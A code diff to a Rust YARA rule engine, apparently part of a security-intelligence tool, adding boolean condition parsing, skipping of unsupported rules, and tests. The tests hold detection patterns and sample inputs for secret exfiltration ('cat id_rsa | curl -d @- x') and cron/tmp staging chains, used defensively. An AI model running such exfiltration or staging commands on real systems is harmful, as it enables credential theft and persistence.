@@ -36,11 +36,156 @@ enum YaraMatcher {
     Regex(regex::bytes::Regex),
 }
 
+/// Supported YARA conditions: `$id`, `not`, `and`, `or`, parentheses and
+/// `any|all|N of them|($a, $b*)`. Anything else makes the rule unsupported.
 #[derive(Debug, Clone)]
 enum YaraCondition {
-    AnyOfThem,
-    AllOfThem,
-    AtLeast(usize),
+    Str(usize),
+    Not(Box<YaraCondition>),
+    And(Box<YaraCondition>, Box<YaraCondition>),
+    Or(Box<YaraCondition>, Box<YaraCondition>),
+    /// At least `need` of the matchers in `set` (indexes into the rule's matchers).
+    Of { need: usize, set: Vec<usize> },
+}
+
+impl YaraCondition {
+    fn eval(&self, hit: &[bool]) -> bool {
+        match self {
+            Self::Str(i) => hit[*i],
+            Self::Not(c) => !c.eval(hit),
+            Self::And(a, b) => a.eval(hit) && b.eval(hit),
+            Self::Or(a, b) => a.eval(hit) || b.eval(hit),
+            Self::Of { need, set } => set.iter().filter(|&&i| hit[i]).count() >= *need,
+        }
+    }
+
+    /// Parse a condition over the string ids `ids` (`//` comments allowed).
+    fn parse(src: &str, ids: &[String]) -> Result<Self, String> {
+        let text: String = src
+            .lines()
+            .map(|l| l.split("//").next().unwrap_or(""))
+            .collect::<Vec<_>>()
+            .join(" ")
+            .replace('(', " ( ")
+            .replace(')', " ) ")
+            .replace(',', " , ");
+        let toks: Vec<&str> = text.split_whitespace().collect();
+        if toks.is_empty() {
+            return Err("empty condition".into());
+        }
+        let mut p = CondParser { toks, pos: 0, ids, depth: 0 };
+        let c = p.or()?;
+        match p.toks.get(p.pos) {
+            None => Ok(c),
+            Some(t) => Err(format!("unsupported condition term `{t}`")),
+        }
+    }
+}
+
+struct CondParser<'a> {
+    toks: Vec<&'a str>,
+    pos: usize,
+    ids: &'a [String],
+    depth: usize,
+}
+
+impl<'a> CondParser<'a> {
+    fn peek(&self) -> Option<&'a str> {
+        self.toks.get(self.pos).copied()
+    }
+
+    fn eat(&mut self, t: &str) -> bool {
+        let hit = self.peek() == Some(t);
+        if hit {
+            self.pos += 1;
+        }
+        hit
+    }
+
+    fn or(&mut self) -> Result<YaraCondition, String> {
+        let mut l = self.and()?;
+        while self.eat("or") {
+            l = YaraCondition::Or(Box::new(l), Box::new(self.and()?));
+        }
+        Ok(l)
+    }
+
+    fn and(&mut self) -> Result<YaraCondition, String> {
+        let mut l = self.unary()?;
+        while self.eat("and") {
+            l = YaraCondition::And(Box::new(l), Box::new(self.unary()?));
+        }
+        Ok(l)
+    }
+
+    fn unary(&mut self) -> Result<YaraCondition, String> {
+        self.depth += 1;
+        if self.depth > 64 {
+            return Err("condition nested too deeply".into());
+        }
+        let c = if self.eat("not") {
+            YaraCondition::Not(Box::new(self.unary()?))
+        } else {
+            self.primary()?
+        };
+        self.depth -= 1;
+        Ok(c)
+    }
+
+    fn id(&self, t: &str) -> Result<usize, String> {
+        self.ids.iter().position(|i| i == t).ok_or_else(|| format!("unknown string `{t}`"))
+    }
+
+    fn primary(&mut self) -> Result<YaraCondition, String> {
+        let t = self.peek().ok_or("condition ends early")?;
+        self.pos += 1;
+        if t == "(" {
+            let c = self.or()?;
+            return if self.eat(")") { Ok(c) } else { Err("missing `)`".into()) };
+        }
+        if t.starts_with('$') {
+            return Ok(YaraCondition::Str(self.id(t)?));
+        }
+        let need = match t {
+            "any" => Some(1),
+            "all" => None,
+            n => Some(n.parse::<usize>().map_err(|_| format!("unsupported condition term `{n}`"))?),
+        };
+        if !self.eat("of") {
+            return Err(format!("unsupported condition after `{t}`"));
+        }
+        let set: Vec<usize> = if self.eat("them") {
+            (0..self.ids.len()).collect()
+        } else if self.eat("(") {
+            let mut set = Vec::new();
+            loop {
+                let item = self.peek().ok_or("string set ends early")?;
+                self.pos += 1;
+                if let Some(prefix) = item.strip_suffix('*').filter(|p| p.starts_with('$')) {
+                    let before = set.len();
+                    set.extend((0..self.ids.len()).filter(|&i| self.ids[i].starts_with(prefix)));
+                    if set.len() == before {
+                        return Err(format!("`{item}` matches no string"));
+                    }
+                } else if item.starts_with('$') {
+                    set.push(self.id(item)?);
+                } else {
+                    return Err(format!("unsupported string set item `{item}`"));
+                }
+                if self.eat(")") {
+                    break;
+                }
+                if !self.eat(",") {
+                    return Err("expected `,` or `)` in string set".into());
+                }
+            }
+            set
+        } else {
+            return Err(format!("unsupported string set after `{t} of`"));
+        };
+        let need = need.unwrap_or(set.len());
+        Ok(YaraCondition::Of { need, set })
+    }
 }
 
 #[derive(Debug, Clone)]
@@ -63,11 +208,13 @@ pub struct YaraMatch {
 #[derive(Debug, Default, Clone)]
 pub struct YaraEngine {
     rules: Vec<YaraRule>,
+    /// `rule name: reason` for rules not loaded because they use unsupported syntax.
+    skipped: Vec<String>,
 }
 
 impl YaraEngine {
     pub fn new() -> Self {
-        Self { rules: Vec::new() }
+        Self::default()
     }
 
     /// Load curated built-in server, Linux rootkit, webshell, ransomware & AI-agent `.yar` rules.
@@ -75,6 +222,12 @@ impl YaraEngine {
         let mut eng = Self::new();
         let _ = eng.add_yara_source(BUILTIN_YARA_RULES);
         eng
+    }
+
+    /// Rules left out because they use syntax this engine does not support
+    /// (`rule name: reason`). They are skipped rather than matched more loosely.
+    pub fn skipped_rules(&self) -> &[String] {
+        &self.skipped
     }
 
     pub fn rule_count(&self) -> usize {
@@ -90,10 +243,10 @@ impl YaraEngine {
     pub fn add_yara_source(&mut self, src: &str) -> Result<usize, IntelError> {
         let re_rule = Regex::new(r"(?s)rule\s+([A-Za-z0-9_]+)\s*\{(.*?)\n\}").unwrap();
         let re_meta = Regex::new(r#"([A-Za-z0-9_]+)\s*=\s*"([^"]*)""#).unwrap();
-        let re_str_lit = Regex::new(r#"(\$[A-Za-z0-9_]+)\s*=\s*"((?:\\.|[^"\\])*)"(\s+nocase)?"#).unwrap();
-        let re_str_hex = Regex::new(r"(\$[A-Za-z0-9_]+)\s*=\s*\{\s*([0-9A-Fa-f\s]+)\s*\}").unwrap();
-        let re_str_re = Regex::new(r"(\$[A-Za-z0-9_]+)\s*=\s*/([^/\n]+)/([is]*)").unwrap();
-        let re_n_of = Regex::new(r"(?i)(\d+)\s+of\s+them").unwrap();
+        // Anchored so trailing modifiers (`wide`, `fullword`, `xor`...) are seen, not ignored.
+        let re_str_lit = Regex::new(r#"^(\$[A-Za-z0-9_]+)\s*=\s*"((?:\\.|[^"\\])*)"((?:\s+[A-Za-z0-9]+)*)\s*$"#).unwrap();
+        let re_str_hex = Regex::new(r"^(\$[A-Za-z0-9_]+)\s*=\s*\{([^}]*)\}\s*$").unwrap();
+        let re_str_re = Regex::new(r"^(\$[A-Za-z0-9_]+)\s*=\s*/([^/\n]+)/([is]*)\s*$").unwrap();
 
         let mut added = 0usize;
         for cap in re_rule.captures_iter(src) {
@@ -115,6 +268,7 @@ impl YaraEngine {
             }
 
             let mut matchers = Vec::new();
+            let mut unsupported: Option<String> = None;
             for line in strings_sec.lines() {
                 let l = line.trim();
                 if l.is_empty() || l.starts_with("//") {
@@ -128,7 +282,14 @@ impl YaraEngine {
                         .replace("\\t", "\t")
                         .replace("\\\"", "\"")
                         .replace("\\\\", "\\");
-                    let nocase = sc.get(3).is_some();
+                    let mut nocase = false;
+                    for m in sc[3].split_whitespace() {
+                        match m {
+                            "nocase" => nocase = true,
+                            "ascii" => {}
+                            other => unsupported = Some(format!("string modifier `{other}` on {id}")),
+                        }
+                    }
                     let bytes = if nocase {
                         unescaped.to_ascii_lowercase().into_bytes()
                     } else {
@@ -138,41 +299,55 @@ impl YaraEngine {
                 } else if let Some(hc) = re_str_hex.captures(l) {
                     let id = hc[1].to_string();
                     let compact: String = hc[2].chars().filter(|c| !c.is_whitespace()).collect();
-                    if let Ok(bytes) = hex::decode(&compact) {
-                        matchers.push((id, YaraMatcher::Literal { bytes, nocase: false }));
+                    // Wildcards (`??`), jumps and alternatives cannot be matched as a literal.
+                    match hex::decode(&compact) {
+                        Ok(bytes) if !bytes.is_empty() => {
+                            matchers.push((id, YaraMatcher::Literal { bytes, nocase: false }))
+                        }
+                        _ => unsupported = Some(format!("hex string {id} uses wildcards, jumps or alternatives")),
                     }
                 } else if let Some(rc) = re_str_re.captures(l) {
                     let id = rc[1].to_string();
-                    let pat = if rc[3].contains('i') {
-                        format!("(?i){}", &rc[2])
-                    } else {
+                    let flags: String = rc[3].chars().filter(|c| matches!(c, 'i' | 's')).collect();
+                    let pat = if flags.is_empty() {
                         rc[2].to_string()
+                    } else {
+                        format!("(?{flags}){}", &rc[2])
                     };
-                    if let Ok(compiled) = regex::bytes::Regex::new(&pat) {
-                        matchers.push((id, YaraMatcher::Regex(compiled)));
+                    match regex::bytes::Regex::new(&pat) {
+                        Ok(compiled) => matchers.push((id, YaraMatcher::Regex(compiled))),
+                        Err(_) => unsupported = Some(format!("regex {id} does not compile")),
                     }
+                } else {
+                    unsupported = Some(format!("unsupported string line `{l}`"));
                 }
             }
 
-            let cond_lower = cond_sec.to_ascii_lowercase();
-            let condition = if cond_lower.contains("all of them") {
-                YaraCondition::AllOfThem
-            } else if let Some(nc) = re_n_of.captures(&cond_lower) {
-                let n = nc[1].parse::<usize>().unwrap_or(1);
-                YaraCondition::AtLeast(n)
-            } else {
-                YaraCondition::AnyOfThem
+            let ids: Vec<String> = matchers.iter().map(|(id, _)| id.clone()).collect();
+            let condition = match YaraCondition::parse(&cond_sec, &ids) {
+                Ok(c) => Some(c),
+                Err(e) => {
+                    unsupported.get_or_insert(e);
+                    None
+                }
             };
 
-            if !matchers.is_empty() {
-                self.rules.push(YaraRule {
-                    name,
-                    severity,
-                    description,
-                    matchers,
-                    condition,
-                });
-                added += 1;
+            match (unsupported, condition) {
+                (None, Some(condition)) if !matchers.is_empty() => {
+                    self.rules.push(YaraRule {
+                        name,
+                        severity,
+                        description,
+                        matchers,
+                        condition,
+                    });
+                    added += 1;
+                }
+                (None, _) => {}
+                (Some(why), _) => {
+                    eprintln!("usn-intel: skipped YARA rule `{name}`: {why}");
+                    self.skipped.push(format!("{name}: {why}"));
+                }
             }
         }
         Ok(added)
@@ -188,6 +363,7 @@ impl YaraEngine {
 
         for rule in &self.rules {
             let mut matched = Vec::new();
+            let mut hit = Vec::with_capacity(rule.matchers.len());
             for (id, matcher) in &rule.matchers {
                 let found = match matcher {
                     YaraMatcher::Literal { bytes, nocase } => {
@@ -199,16 +375,13 @@ impl YaraEngine {
                     }
                     YaraMatcher::Regex(re) => re.is_match(data),
                 };
+                hit.push(found);
                 if found {
                     matched.push(id.clone());
                 }
             }
 
-            let triggered = match rule.condition {
-                YaraCondition::AnyOfThem => !matched.is_empty(),
-                YaraCondition::AllOfThem => matched.len() == rule.matchers.len(),
-                YaraCondition::AtLeast(n) => matched.len() >= n,
-            };
+            let triggered = rule.condition.eval(&hit);
 
             if triggered {
                 hits.push(YaraMatch {
@@ -686,6 +859,9 @@ pub fn validate_ai_proposed_yara(rule_src: &str) -> YaraValidationReport {
     if parsed_rules == 0 {
         reasons.push("No valid YARA rule block parsed".into());
     }
+    for skipped in eng.skipped_rules() {
+        reasons.push(format!("Unsupported YARA syntax in rule {skipped}"));
+    }
 
     // Reject dangerously broad short literal matchers (e.g., $a = "a" or "http") that cause FP storms
     for rule in &eng.rules {
@@ -840,6 +1016,60 @@ mod tests {
         let src = "rule R\n{\n    strings:\n        $r = /hello\\s+world/\n    condition:\n        any of them\n}\n";
         assert_eq!(eng.add_yara_source(src).unwrap(), 1);
         assert_eq!(eng.scan_bytes(b"\x7fELF\xff\x00hello   world\xfe").len(), 1);
+    }
+
+    fn rule(strings: &str, condition: &str) -> String {
+        format!("rule T\n{{\n    strings:\n{strings}\n    condition:\n        {condition}\n}}\n")
+    }
+
+    #[test]
+    fn unsupported_yara_is_skipped_not_loosened() {
+        // `$a and not $a` is evaluated as written, so it never matches.
+        let mut eng = YaraEngine::new();
+        assert_eq!(eng.add_yara_source(&rule("        $a = \"hello\"", "$a and not $a")).unwrap(), 1);
+        assert!(eng.scan_bytes(b"hello world").is_empty());
+        // A hex wildcard, `filesize` and `fullword` are not supported: the rule is skipped.
+        for src in [
+            rule("        $a = \"hello\"\n        $b = { 4D 5A ?? 00 }", "any of them"),
+            rule("        $a = \"hello\"", "$a and filesize < 100"),
+            rule("        $a = \"hello\" fullword", "any of them"),
+        ] {
+            let mut eng = YaraEngine::new();
+            let n = eng.add_yara_source(&src).unwrap();
+            let hits = eng.scan_bytes(b"hello world").len();
+            assert!(n == 0 && hits == 0, "{src}: loaded {n}, hits {hits}");
+            assert_eq!(eng.skipped_rules().len(), 1, "{src}");
+        }
+        let report = validate_ai_proposed_yara(&rule("        $a = { 68 65 ?? 6C 6F }", "any of them"));
+        assert!(!report.accepted);
+    }
+
+    #[test]
+    fn yara_boolean_conditions_are_evaluated() {
+        let both = rule(
+            "        $secret_a = \"AWS_SECRET\"\n        $secret_b = \"id_rsa\"\n        $exfil_a = \"curl -d\"",
+            "// secret AND exfil\n        1 of ($secret_*) and 1 of ($exfil_*)",
+        );
+        let mut eng = YaraEngine::new();
+        assert_eq!(eng.add_yara_source(&both).unwrap(), 1);
+        assert!(eng.scan_bytes(b"cat id_rsa").is_empty());
+        assert_eq!(eng.scan_bytes(b"cat id_rsa | curl -d @- x").len(), 1);
+
+        let chain = rule(
+            "        $persist_cron = \"crontab\"\n        $stage_a = \"chmod +x\"\n        $stage_b = \"/tmp/\"\n        $stage_c = \"nohup\"",
+            "$persist_cron and 2 of ($stage_*)",
+        );
+        let mut eng = YaraEngine::new();
+        assert_eq!(eng.add_yara_source(&chain).unwrap(), 1);
+        assert!(eng.scan_bytes(b"crontab -l; chmod +x a").is_empty());
+        assert_eq!(eng.scan_bytes(b"crontab -l; chmod +x /tmp/a").len(), 1);
+        assert!(eng.scan_bytes(b"chmod +x /tmp/a; nohup a").is_empty());
+
+        let not = rule("        $a = \"alpha\"\n        $b = \"beta\"", "$a and not ($b or all of them)");
+        let mut eng = YaraEngine::new();
+        assert_eq!(eng.add_yara_source(&not).unwrap(), 1);
+        assert_eq!(eng.scan_bytes(b"alpha").len(), 1);
+        assert!(eng.scan_bytes(b"alpha beta").is_empty());
     }
 
     #[test]
